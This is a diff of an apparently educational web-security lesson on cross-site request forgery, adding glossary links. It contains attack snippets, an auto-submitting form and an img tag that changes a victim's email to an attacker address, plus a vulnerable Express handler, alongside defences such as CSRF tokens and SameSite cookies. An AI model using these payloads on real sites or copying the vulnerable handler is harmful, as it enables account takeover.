 \`\`\`html
 <!-- on attacker.example. Alice only has to open this page while logged in to the bank -->
@@ -1210,7 +1210,7 @@ That is **cross-site request forgery**. The attacker can't read the response (SO
 <script>document.forms[0].submit()</script>
 \`\`\`
 
-Changing the contact email is a classic first step to **account takeover**: the attacker then clicks "forgot password", and the reset link goes to them.
+Changing the contact email is a classic first step to **[[account-takeover|account takeover]]**: the attacker then clicks "forgot password", and the reset link goes to them.
 
 ## GET makes it trivial
 
@@ -1220,7 +1220,7 @@ If the state change is a **GET**, the attacker doesn't even need a page of their
 <img src="https://bank.example/account/email?email=attacker@evil.example">
 \`\`\`
 
-A link in an email, an image in a forum post, a chat preview: anything that makes the victim's browser load the URL. HTTP's rule that **GET must be safe** (have no side effects) isn't pedantry; the whole web assumes it. Browsers prefetch links, crawlers follow them, proxies cache them, and, as you'll see below, SameSite cookies let them through.
+A link in an email, an image in a forum post, a chat preview: anything that makes the victim's browser load the URL. [[http|HTTP]]'s rule that **GET must be safe** (have no side effects) isn't pedantry; the whole web assumes it. Browsers prefetch links, crawlers follow them, proxies cache them, and, as you'll see below, [[samesite|SameSite]] cookies let them through.
 
 \`\`\`js
 // Express, VULNERABLE: a state change on GET, authenticated only by the cookie
@@ -1242,9 +1242,9 @@ app.get('/account/email', requireSession, (req, res) => {
 
 \`Lax\` stops the hidden-form attack and the \`<img>\` attack. It **does not** stop a victim clicking, or being redirected to, a link whose GET changes state. So a GET with side effects is exploitable even in a modern browser with good defaults. There are other gaps too:
 
-- **Same-site isn't same-origin.** An attacker who controls \`blog.example.com\`, or finds an XSS there, is *same-site* with \`bank.example.com\`, so SameSite lets their requests through.
+- **[[same-site|Same-site]] isn't same-origin.** An attacker who controls \`blog.example.com\`, or finds an [[xss|XSS]] there, is *same-site* with \`bank.example.com\`, so SameSite lets their requests through.
 - **Defaults differ.** Chrome's Lax-by-default only applies when the cookie doesn't set \`SameSite\` itself, and for two minutes after such a cookie is set, Chrome still sends it on cross-site top-level POSTs. Older browsers and some embedded webviews don't enforce SameSite at all.
-- **Method override.** Frameworks that accept \`?_method=POST\` on a GET let an attacker turn a top-level GET into a POST.
+- **[[method-override|Method override]].** Frameworks that accept \`?_method=POST\` on a GET let an attacker turn a top-level GET into a POST.
 
 SameSite is a strong second layer, not your only one.
 
@@ -1252,7 +1252,7 @@ SameSite is a strong second layer, not your only one.
 
 **1. Never change state on GET.** Use \`POST\`/\`PUT\`/\`PATCH\`/\`DELETE\`, and make your router reject the wrong method.
 
-**2. Put a CSRF token on every state-changing request.** It's a random per-session (or per-form) value that the server puts in the form and checks on submit. SOP stops the attacker's page from reading it, so the attacker can't forge a valid request.
+**2. Put a [[csrf-token|CSRF token]] on every state-changing request.** It's a random per-session (or per-form) value that the server puts in the form and checks on submit. SOP stops the attacker's page from reading it, so the attacker can't forge a valid request.
 
 \`\`\`js
 // Express: FIXED (synchronizer-token pattern; in practice use your framework's
@@ -1267,15 +1267,15 @@ app.post('/account/email', requireSession, (req, res) => {
 })
 \`\`\`
 
-Django, Rails, Laravel and Spring Security turn CSRF protection on by default. The usual bugs there are \`@csrf_exempt\` added to endpoints "to make the integration work", and APIs that accept form-encoded bodies with cookie authentication.
+Django, Rails, Laravel and Spring Security turn CSRF protection on by default. The usual bugs there are \`@csrf_exempt\` added to endpoints "to make the integration work", and APIs that accept form-encoded bodies with cookie [[authentication|authentication]].
 
-**3. Cookie flags.** Use \`SameSite=Lax\` or \`Strict\` on session cookies. \`Strict\` suits high-value apps like banking or admin panels, where looking logged out after following a link is acceptable.
+**3. Cookie flags.** Use \`SameSite=Lax\` or \`Strict\` on [[session|session]] cookies. \`Strict\` suits high-value apps like banking or admin panels, where looking logged out after following a link is acceptable.
 
 **4. Check where the request came from.** Modern browsers send \`Sec-Fetch-Site: cross-site\` on cross-site requests. Rejecting cross-site non-GET requests based on it, or on the \`Origin\` header, is a cheap extra layer.
 
-**5. Re-authenticate for critical actions.** Changing the email, the password or 2FA settings should require the current password or a fresh 2FA code. Then neither CSRF nor XSS can do it silently.
+**5. Re-authenticate for critical actions.** Changing the email, the password or [[mfa|2FA]] settings should require the current password or a fresh 2FA code. Then neither CSRF nor XSS can do it silently.
 
-**APIs that use \`Authorization: Bearer\` headers** instead of cookies aren't vulnerable to classic CSRF, because the browser doesn't attach that header automatically. If you move the token into a cookie "for convenience", CSRF is back.
+**APIs that use [[bearer-token|\`Authorization: Bearer\`]] headers** instead of cookies aren't vulnerable to classic CSRF, because the browser doesn't attach that header automatically. If you move the token into a cookie "for convenience", CSRF is back.
 `,
       challenge: {
         type: 'browser',
